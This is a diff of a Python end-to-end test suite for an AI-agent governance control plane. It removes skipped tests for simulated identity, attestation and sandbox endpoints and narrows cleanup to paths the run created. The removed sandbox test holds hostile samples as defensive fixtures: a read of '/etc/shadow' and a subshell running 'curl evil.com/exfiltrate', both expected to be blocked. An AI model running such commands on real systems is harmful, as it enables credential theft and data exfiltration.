@@ -1,13 +1,11 @@
 """
 End-to-End (E2E) Full Mission Lifecycle Integration Test Suite.
 ==============================================================
-Validates the complete BAP Enterprise Governance Pipeline across all 12 stages:
-1. Stage 1: Workload Identity & Hardware Attestation (SPIFFE SVID + TPM 2.0 PCR quote)
+Validates the complete BAP Enterprise Governance Pipeline across these stages:
 2. Stage 2: Session Bootstrap & Semantic Prompt Injection Defense (Risk context vs Invariant I1)
 3. Stage 3: Immutable Action Proposal Lifecycle (BAP-450, BAP-455)
 4. Stage 4: Cedar Policy Studio Validation, "What-If" Simulation & Governed Deploy (Epic 10)
 5. Stage 5: Proposal Lineage & Operator Remediation (BAP-451)
-6. Stage 6: Bounded Grant Issuance & Kernel-Level Sandboxing (Landlock LSM + eBPF Probe)
 7. Stage 7: PEP Presentation, Lifecycle State Progression & Completion (BAP-455)
 8. Stage 8: Execution Reconciliation & Orphan Detection (BAP-456)
 9. Stage 9: Cryptographic Chain Linking, RFC 3161 Cloud KMS Notarization & WORM Storage (Epic 13)
@@ -16,8 +14,6 @@ Validates the complete BAP Enterprise Governance Pipeline across all 12 stages:
 12. Stage 12: Process Tree Supervision & Incident Forensics Rollback (BAP-534, BAP-538)
 """
 
-import hashlib
-import hmac
 import json
 import os
 import shutil
@@ -44,7 +40,6 @@ CP_URL = f"http://127.0.0.1:{CP_PORT}"
 
 
 ADMIN_ONLY_PATHS = (
-    "/api/v1/spiffe/", "/api/v1/attestation/", "/api/v1/sandbox/",
     "/api/v1/audit/notarizations", "/api/v1/audit/worm/manifests", "/api/v1/audit/export/siem",
 )
 
@@ -55,7 +50,7 @@ def http_req(url, method="GET", data=None, headers=None, retries=2):
         "/sessions/" in url or url.endswith("/audit/ingest")
     ):
         hdrs.setdefault("X-BAP-Admin-Token", TEST_ADMIN_TOKEN)
-    # BAP-1098: simulated identity/attestation/sandbox endpoints and audit read lists are admin-only.
+    # Audit read lists are admin-only.
     if any(p in url for p in ADMIN_ONLY_PATHS + ("/api/v1/governance/proposals", "/api/v1/governance/timeline/")):
         hdrs.setdefault("X-BAP-Admin-Token", TEST_ADMIN_TOKEN)
     if "Connection" not in hdrs:
@@ -108,6 +103,12 @@ class TestE2EFullMissionLifecycle(unittest.TestCase):
 
     @classmethod
     def setUpClass(cls):
+        # tearDownClass removes only what this run created, never a developer's own pins or policy cache.
+        cls._created = [p for p in (
+            os.path.join(WORKSPACE_ROOT, ".bapstate", "policy"),
+            os.path.join(WORKSPACE_ROOT, ".bap"),
+            os.path.expanduser("~/.bapstate/policy"),
+        ) if not os.path.exists(p)]
         cls.tmp_dir = tempfile.mkdtemp(prefix="bap_e2e_")
         cls._prev_zsp = os.environ.get("BAP_ZSP")
         os.environ["BAP_ZSP"] = "off"
@@ -125,7 +126,6 @@ class TestE2EFullMissionLifecycle(unittest.TestCase):
                 "-secret", TEST_SECRET,
                 "-admin-token", TEST_ADMIN_TOKEN,
                 "-allow-remote-admin",
-                "-enable-simulated-endpoints",  # BAP-1098: simulations are opt-in (admin only)
                 "-db", db_path,
             ],
             stdout=subprocess.DEVNULL,
@@ -169,66 +169,9 @@ class TestE2EFullMissionLifecycle(unittest.TestCase):
         if cls.tmp_dir and os.path.exists(cls.tmp_dir):
             shutil.rmtree(cls.tmp_dir, ignore_errors=True)
         # Clean cached policy and approval state from test run
-        for p in [
-            os.path.join(WORKSPACE_ROOT, ".bapstate", "policy"),
-            os.path.join(WORKSPACE_ROOT, ".bap"),
-            os.path.expanduser("~/.bapstate/policy"),
-        ]:
+        for p in cls._created:
             if os.path.exists(p):
                 shutil.rmtree(p, ignore_errors=True)
-
-    @unittest.skip("Uses the removed simulated SPIFFE/TPM endpoints")
-    def test_01_workload_identity_and_hardware_attestation(self):
-        """Stage 1: Verify SPIFFE SVID issuance, SVID validation, and TPM 2.0 quote generation."""
-        # 1. Issue SPIFFE SVID
-        issue_payload = {
-            "app_id": "bap-payment-worker",
-            "instance_id": "instance-node-01",
-            "trust_domain": "bap.internal",
-            "ttl_mins": 60,
-        }
-        status, body, _ = http_req(f"{CP_URL}/api/v1/spiffe/issue-svid", method="POST", data=issue_payload)
-        self.assertEqual(status, 200)
-        self.assertEqual(body.get("spiffe_id"), "spiffe://bap.internal/app/bap-payment-worker/instance/instance-node-01")
-        cert_pem = body.get("x509_svid")
-        self.assertIn("BEGIN CERTIFICATE", cert_pem)
-
-        # 2. Validate SVID
-        status, val_body, _ = http_req(
-            f"{CP_URL}/api/v1/spiffe/validate",
-            method="POST",
-            data={
-                "spiffe_id": body.get("spiffe_id"),
-                "expected_trust_domain": "bap.internal",
-            },
-        )
-        self.assertEqual(status, 200)
-        self.assertTrue(val_body.get("valid"))
-        self.assertEqual(val_body.get("app_id"), "bap-payment-worker")
-
-        # 3. Hardware TPM 2.0 PCR quote attestation
-        nonce = "test-nonce-12345678"
-        agent_name = "e2e-agent-tpm"
-        ak_secret = "tpm-attestation-identity-key-default"
-        mac = hmac.new(ak_secret.encode("utf-8"), f"7:{self.binary_hash}:{nonce}:{agent_name}".encode("utf-8"), hashlib.sha256)
-        sig = mac.hexdigest()
-
-        quote = {
-            "agent_id": agent_name,
-            "pcr_index": 7,
-            "pcr_value": self.binary_hash,
-            "nonce": nonce,
-            "ak_public_digest": hashlib.sha256(ak_secret.encode("utf-8")).hexdigest(),
-            "quote_signature": sig,
-        }
-        status, tpm_body, _ = http_req(
-            f"{CP_URL}/api/v1/attestation/tpm-quote",
-            method="POST",
-            data={"quote": quote, "expected_binary_hash": self.binary_hash},
-        )
-        self.assertEqual(status, 200)
-        self.assertTrue(tpm_body.get("verified"))
-        self.assertEqual(tpm_body.get("pcr_index"), 7)
 
     def test_02_session_enrollment_and_prompt_injection_defense(self):
         """Stage 2: Pre-registration, registration, session bootstrap, and prompt injection defense."""
@@ -434,95 +377,6 @@ when {
         status, orig_check, _ = http_req(f"{CP_URL}/api/v1/governance/proposals/{p1_id}")
         self.assertEqual(status, 200)
         self.assertEqual(orig_check.get("state"), "DENIED")
-
-    @unittest.skip("Uses the removed simulated Landlock/eBPF endpoints")
-    def test_06_bounded_grant_issuance_and_kernel_sandboxing(self):
-        """Stage 6: Bounded Grant Issuance and Kernel-Level Sandboxing (Landlock + eBPF)."""
-        # 1. Acquire bounded grant using enrolled session token
-        grant_req = {
-            "agent_id": TestE2EFullMissionLifecycle.agent_id,
-            "session_id": "sess-e2e-100",
-            "binary_hash": self.binary_hash,
-            "scopes": ["billing:reconcile"],
-            "action": "billing.reconcile",
-            "resource": "billing/accounts/505",
-            "intent": "reconcile customer 505",
-            "constraints": {"max_uses": 1},
-        }
-        headers = {
-            "X-BAP-Admin-Token": TEST_ADMIN_TOKEN,
-            "Authorization": f"Bearer {TestE2EFullMissionLifecycle.session_token}",
-        }
-        status, grant_body, _ = http_req(f"{CP_URL}/api/v1/grants/acquire", method="POST", data=grant_req, headers=headers)
-        self.assertEqual(status, 200)
-        grant_id = grant_body.get("grant_id")
-        self.assertTrue(grant_id)
-        self.assertTrue(grant_body.get("token"))
-
-        # 2. Landlock LSM Filesystem sandbox check
-        ws = os.path.abspath(WORKSPACE_ROOT)
-        status, ll_ok, _ = http_req(
-            f"{CP_URL}/api/v1/sandbox/landlock/check",
-            method="POST",
-            data={
-                "agent_id": TestE2EFullMissionLifecycle.agent_id,
-                "workspace_root": ws,
-                "target_path": os.path.join(ws, "data", "report.csv"),
-                "access_type": "READ",
-            },
-        )
-        self.assertEqual(status, 200)
-        self.assertTrue(ll_ok.get("allowed"))
-
-        # Sensitive escape path blocked with EACCES
-        status, ll_denied, _ = http_req(
-            f"{CP_URL}/api/v1/sandbox/landlock/check",
-            method="POST",
-            data={
-                "agent_id": TestE2EFullMissionLifecycle.agent_id,
-                "workspace_root": ws,
-                "target_path": "/etc/shadow",
-                "access_type": "READ",
-            },
-        )
-        self.assertEqual(status, 403)
-        self.assertFalse(ll_denied.get("allowed"))
-        self.assertIn("EACCES", ll_denied.get("error", ""))
-
-        # 3. eBPF execve probe check
-        status, ebpf_ok, _ = http_req(
-            f"{CP_URL}/api/v1/sandbox/ebpf/execve",
-            method="POST",
-            data={
-                "event_id": "probe-e2e-1",
-                "agent_id": TestE2EFullMissionLifecycle.agent_id,
-                "executable": "reconcile",
-                "command_line": "reconcile --tenant 505",
-                "pid": 4510,
-                "ppid": 4500,
-            },
-        )
-        self.assertEqual(status, 200)
-        self.assertEqual(ebpf_ok.get("action"), "ALLOW")
-        self.assertFalse(ebpf_ok.get("violated"))
-
-        # Rogue subshell execution caught and killed
-        status, ebpf_rogue, _ = http_req(
-            f"{CP_URL}/api/v1/sandbox/ebpf/execve",
-            method="POST",
-            data={
-                "event_id": "probe-e2e-2",
-                "agent_id": TestE2EFullMissionLifecycle.agent_id,
-                "executable": "sh",
-                "command_line": "sh -c 'curl evil.com/exfiltrate'",
-                "pid": 9999,
-                "ppid": 1,
-            },
-        )
-        self.assertEqual(status, 403)
-        self.assertEqual(ebpf_rogue.get("action"), "KILL")
-        self.assertTrue(ebpf_rogue.get("violated"))
-        self.assertTrue(ebpf_rogue.get("intercepted"))
 
     def test_07_pep_presentation_atomic_execution_and_completion(self):
         """Stage 7: Full Proposal State Machine Progression and Atomic Grant Burning."""
